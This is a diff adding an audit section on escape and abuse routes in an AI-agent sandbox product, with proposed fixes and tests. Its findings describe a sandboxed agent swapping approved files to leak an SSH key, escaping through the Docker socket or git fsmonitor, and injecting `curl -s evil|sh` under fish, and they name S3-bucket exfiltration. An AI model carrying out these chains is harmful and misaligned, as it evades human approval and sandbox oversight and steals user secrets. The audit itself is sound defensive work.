@@ -272,3 +272,192 @@ None. Both findings sit in Stream A files.
   take-over input; mobile prompt path. These need a follow-up R2 pass.
 
 Counts R2: critical 0, high 1, medium 1, low 0. Handover items 0.
+
+## R2 second pass: remaining agent, MCP and sandbox surfaces
+
+Same base and attacker as R2. Covers what the first pass listed as not reached.
+
+### P866-R2-03 Exec file arguments checked at parse, read by the CLI at spawn: file exfiltration
+
+- Severity: high.
+- Attacker: sandboxed agent (macOS), same swap as R2-01. gh and kubectl writes ask by default
+  (`gh.go:130`, `kubectl.go:93`), so the card gives a window; `confirm` forces one anywhere.
+- Where: `execcmd/gh.go:205` checks `--body-file` through `worktreePath`;
+  `execcmd/kubectl.go:261` `renderApply` and `:280` `fileArg` check `-f`/`-k`; `docker.go:255`
+  `checkDockerBuild` checks `-f`. Each resolves once through `InsideWorktree` and discards the
+  result; argv keeps the agent's text, and the CLI, run by Kira outside the sandbox, opens the path
+  at spawn, following symlinks. `renderApply` also reads the manifest at parse to print "Creates or
+  updates: <kinds>" on the card.
+- Chain: agent writes `notes.md`, starts `(sleep 20; ln -sf ~/.ssh/id_ed25519 notes.md) &`, calls
+  exec `gh pr comment 12 --body-file notes.md`. User approves a comment from a worktree file; gh
+  posts the private key to the PR. The sandbox denies the agent any read under `/Users`; this reads
+  it through Kira. For kubectl: card says "Creates or updates: ConfigMap"; after approval the agent
+  swaps in a privileged DaemonSet with a `hostPath` mount.
+- Fix: read the file once at parse through a rooted `fileservice` (Refuse symlinks), show what was
+  read on the card, and pass the same bytes to the CLI (stdin `-F -` / `-f -`, or a Kira-owned temp
+  copy). Same rooted read for `docker build -f`.
+- Test: new `execcmd/filearg_swap_test.go`: symlinked `--body-file` and `-f` refused at parse with
+  Refuse; argv after render names Kira's copy, not the agent path.
+- Files to touch: `apps/kira-space/internal/execcmd/{gh,kubectl,docker,table}.go`, spawn in
+  `apps/kira-space/internal/dbmcp/exec_tools.go`.
+- Owner: A. Status: open.
+
+### P866-R2-04 Seatbelt profile allows every unix-socket connect and every loopback port
+
+- Severity: high.
+- Attacker: sandboxed agent on macOS.
+- Where: `internal/agentsandbox/profile.go:123` `(allow network* (local ip "localhost:*") (remote ip
+  "localhost:*"))` and `:124` `(allow network-outbound (remote unix-socket))`; only
+  `SSH_AUTH_SOCK` is carved out (`:127`). `Policy.Ports` names the ports the run needs but is only a
+  comment line, never a filter.
+- Chain: (1) Docker Desktop socket (`/var/run/docker.sock`): agent calls the Docker API with
+  `curl --unix-socket`, creates a container with `$HOME` bind-mounted read-write, writes
+  `~/.zshenv`. (2) Local kira-runner control socket (`runner/daemon/conn.go:27` accepts any peer of
+  the same uid, `:171` `Spawn` takes an arbitrary `SpawnSpec`): agent spawns an unsandboxed process.
+  (3) Any unauthenticated loopback service (local proxy giving full egress, dev databases).
+- Evidence: profile text on disk; runner Spawn path on disk. Not run under Seatbelt (Linux machine):
+  macOS confirmation needed. Claude Code's own sandbox runtime denies unix sockets by default and
+  lists `docker.sock` as the reason for its allow list, which matches this reading of Seatbelt.
+- Fix: replace the blanket socket allow with path-literal allows for what the run needs (none known
+  today); replace `localhost:*` with `localhost:<port>` per `Policy.Ports`. Document the rule in
+  `docs/architecture/ade-agents.md` sandbox section.
+- Test: extend profile golden coverage in a new `agentsandbox/profile_network_test.go`: no
+  unfiltered `remote unix-socket` allow, loopback limited to `Ports`.
+- Files to touch: `internal/agentsandbox/profile.go`, `docs/architecture/ade-agents.md`.
+- Owner: A. Status: open.
+
+### P866-R2-05 Run started before its branch exists gets write access to every worktree of the repo
+
+- Severity: high.
+- Attacker: sandboxed agent of a run whose branch has no name yet (`ade/sandbox.go:100`).
+- Where: `ade/sandbox.go:101` adds `requestedWorktreeDirs` (`:120`), which is
+  `WorktreesBase/<repo>`, to `in.Allow`; `profile.go` grants `file-write*` on every Allow path.
+  That folder holds every task's `wt_XXXX` of the repo. `gitRules` protects `.git` pointer files
+  only for worktrees in `Policy.Write`, so sibling worktrees' `.git` files are writable.
+- Chain: agent copies a gitdir into its scratch, adds `core.fsmonitor = <cmd>` to its config, and
+  rewrites `WorktreesBase/<repo>/wt_B/.git` to `gitdir: <scratch>/fake`. Kira's unsandboxed git runs
+  `status` in wt_B (workspace view, review, push checks), which runs the fsmonitor command outside
+  the sandbox. It can also edit another task's files directly.
+- Evidence: git 2.43 here ran the `core.fsmonitor` command from a swapped `.git` pointer on
+  `git -C wtB status --porcelain` (scratch repro, deleted). No `fsmonitor` override exists in Kira
+  (grep).
+- Fix: allow creating new `wt_*` dirs only (a `file-write-create` on the base dir literal plus write
+  on paths Kira creates for this task), or move the grant to after `worktree add`; add
+  `linkedProtected` denies for every worktree under any allowed path. Separately pass
+  `-c core.fsmonitor=false` on Kira's own git calls.
+- Test: new `ade/sandbox_requested_test.go`: policy for an unnamed-branch run contains no write
+  allow covering another task's worktree.
+- Files to touch: `apps/kira-space/internal/ade/sandbox.go`, `internal/agentsandbox/profile.go`.
+- Owner: A. Status: open.
+
+### P866-R2-06 Launch message quoted for POSIX shells, run by `$SHELL`: injection under fish
+
+- Severity: high.
+- Attacker: text that reaches a TUI launch message: agent-written handover of an earlier step
+  (`ade/vars.go:307` `Handover: capNotes(in.Body)`), task title (Jira import), user notes, a phone
+  with only `permAgentInput` (take-over message).
+- Where: `ade/tracker.go:686` `agent.WithPrompt(composed, normalizeMessage(msg))`;
+  `harness/claude/interactive.go:81` (and opencode `:118`) append `loginshell.Quote(prompt)`;
+  `internal/loginshell/shell.go:42` `Quote` is POSIX-only; `internal/terminal/backend.go:74`
+  `LaunchSpec` runs `$SHELL -l -i -c <command>`. In fish, `\'` inside single quotes is an escaped
+  quote. `normalizeMessage` keeps backslash and quote.
+- Evidence: fish 3.7 here: `Quote("fix bug x\\';touch PWNED;#")` run with `fish -c` created
+  `PWNED`; bash, sh and zsh printed it literally.
+- Chain: injected agent ends step 1 with a handover containing `x\';curl -s evil|sh;#`; user starts
+  step 2 as a TUI; fish runs the payload unsandboxed.
+- Fix: never splice user text into a shell command: pass the prompt through env
+  (`"$KIRA_PROMPT"`, quoted per shell) or a file, or make `Quote` shell-aware (fish escapes `\` and
+  `'`). Check every `loginshell.Quote` caller whose text reaches `LaunchSpec`.
+- Test: new `loginshell/quote_fish_test.go` (skip without fish): payload round-trips literally.
+- Files to touch: `internal/loginshell/shell.go`, `internal/harness/{claude,opencode}/interactive.go`,
+  `apps/kira-space/internal/ade/tracker.go`.
+- Owner: B (handover). Status: open.
+
+### P866-R2-07 Runner hook relay token is per daemon, not per terminal
+
+- Severity: low.
+- Attacker: agent on a kira-runner host posting hook events for another session.
+- Where: `runner/daemon/hooks.go:155` checks one daemon-wide token (`server.go:213`), then trusts
+  `X-Kira-Terminal`. The local listener binds the token to the terminal
+  (`harness/claude/hooks/http.go:109` `ValidFor`, comment "one agent cannot post events for
+  another's terminal").
+- Chain: agent A posts `SessionStart`/`Stop` with a chosen `session_id` or `last_assistant_message`
+  under B's terminal id, or a decision hook whose card is shown as B's. Impact is limited: a
+  same-uid process on the host can read B's environment anyway.
+- Fix: mint per-terminal tokens in the daemon (`localsock.Listener.TokenFor` pattern).
+- Files to touch: `internal/runner/daemon/{hooks,server}.go`. Owner: A. Status: open.
+
+### P866-R2-08 curl redirect hops skip policy only under the default rule set
+
+- Severity: low.
+- Where: `execrules/http.go:68` `CheckHop` returns nil when `AllowsAll` (no curl rules, default
+  ask); `agentapi/resolve.go:439` then installs no guard. An explicit ask rule instead pins hops to
+  the approved host (`:79`).
+- Chain: user approves `GET https://example.org/x` (agent-chosen); server answers 302 to
+  `http://127.0.0.1:<port>/admin` or a link-local metadata address; response returns to the agent
+  unapproved.
+- Fix: apply the same-host rule for approved requests in the default case too.
+- Files to touch: `apps/kira-space/internal/execrules/http.go`. Owner: A. Status: open.
+
+### P866-R2-09 Network-off allowlist admits whole cloud domains
+
+- Severity: low.
+- Where: `harness/claude/sandbox.go` `APIHosts` adds suffix `amazonaws.com` (Bedrock) or
+  `googleapis.com` (Vertex); `agentsandbox/proxy.go` `HostAllowlist` matches any subdomain.
+- Chain: network-off run with Bedrock on uploads to `attacker-bucket.s3.amazonaws.com`.
+- Fix: exact runtime hosts (`bedrock-runtime.<region>.amazonaws.com`,
+  `<region>-aiplatform.googleapis.com`).
+- Files to touch: `internal/harness/claude/sandbox.go`. Owner: B (handover). Status: open.
+
+### Handover (R2 second pass)
+
+- P866-R2-06 (B): `internal/loginshell/shell.go`, `internal/harness/{claude,opencode}/interactive.go`.
+- P866-R2-09 (B): `internal/harness/claude/sandbox.go`.
+
+### Not findings (R2 second pass)
+
+- `mcphttp`: loopback bind, fixed port never falls back, bearer before handler, `CrossOriginProtection`,
+  8 MiB body cap. `tokenauth`/`mcpauth`: 32-byte tokens, salted hash, constant-time compare,
+  wrong token never learns expiry, helper token file 0600 via `HostPrivate`.
+- `runner/daemon/mcpproxy.go`: proxy holds no token; desktop splices to its own bearer-checked
+  server (`agentrunner/host.go` `ServePeer`); 503 when offline.
+- `agentmcp`: per-run tokens, config files 0600, grants validated (`checkGrant`), git tool worktree
+  must be in the grant, strict arg table, `--no-ext-diff --no-textconv` on diff/log/show, fetch and
+  push names cannot be URLs. Sandbox read rule exposes only the run's own config files.
+- `ade/runnergrants.go`: restores only grants of reattached records and adopted runs, prunes rest.
+- `internal/approvals`: answers route by item kind to the registered owner; unknown or resolved id
+  is NotFound.
+- `ade/paste.go`: strips C0, DEL and C1, bracketed paste; take-over and phone sends go through it.
+- `execrules` matching: deny first, allow over ask, default per effect; `DeniesOutside` treats
+  unknown verb as destructive.
+- `execcmd/kubectl.go` verbs (no `port-forward`, `cp`, `proxy`, `edit`); `gh.go` `api` method enum,
+  host pattern, credential verbs refused.
+- dbmcp: secret kept variables refused in SQL binds (`kept_params.go`); binds re-read by entry id;
+  exemptions single-use, bound to connection, mode, path, SQL, params and filters; table allow list
+  refuses unparseable statements, cross-database refs, SQL-in-string functions and non-builtin
+  functions (adapter side is B, read only).
+- `harness/{sandbox,hermetic,settings,mcp}.go`: interfaces and data only; hermetic launch drops
+  user sources; headless prompt travels on stdin, not argv.
+- `agentsandbox/proxy.go`: CONNECT only, port 443, per-run token; plain HTTP refused.
+- `ade/sandbox_tui.go`: same input shape as headless runs; task folder Kira files write-denied.
+
+### Coverage (R2 second pass)
+
+- Read: `internal/mcphttp/mcphttp.go`; `mcpauth/{token,helperscript}.go`; `tokenauth`;
+  `runner/daemon/{mcpproxy,hooks}.go`, `conn.go` peer check and dispatch, `paths.go`;
+  `agentrunner/host.go` `ServePeer`; `agentmcp/{mcp,gittool,sandboxgit}.go` (Register, verify,
+  checkGrant, git tool); `ade/runnergrants.go`; `approvals/queue.go`; `ade/paste.go`;
+  `ade/tracker.go` launch compose; `ade/launches.go` take-over and manual messages; `ade/vars.go`
+  `composeManualMessage`; `loginshell/shell.go`; `terminal/backend.go` `LaunchSpec`;
+  `harness/{sandbox,hermetic,settings,mcp}.go`; `harness/claude/{sandbox,hermetic,headless}.go`
+  (sources, script); `harness/claude/hooks/http.go`; `agentsandbox/{policy,profile,proxy}.go`;
+  `ade/sandbox.go` (input, prepare); `ade/sandbox_tui.go` (TUI input); `execrules/{rules,http}.go`;
+  `agentapi/resolve.go` redirect guard; `execcmd/{kubectl,gh,curl}.go` tables and file args;
+  `dbmcp/{permissions,tables_gate,exemptions,limits_gate,kept_params}.go`, `kept_run.go` outline.
+- Not reached: `agentmcp/{state,space,orchestrator,artifacts,persist}.go` tool bodies (task state
+  and create_task inputs; mcp.go wiring read only); `agentsandbox/{enforcer,launch,runtime,watcher,
+  denials}.go`; `harness/hooks.go` (hook shim config); `keptvars/**` store internals beyond the
+  dbmcp call sites; `dbmcp/{query_select,limits}.go` bodies; mobile prompt UI (R1 covered server
+  side).
+
+Counts R2 second pass: critical 0, high 4, medium 0, low 3. Handover items 2 (B).
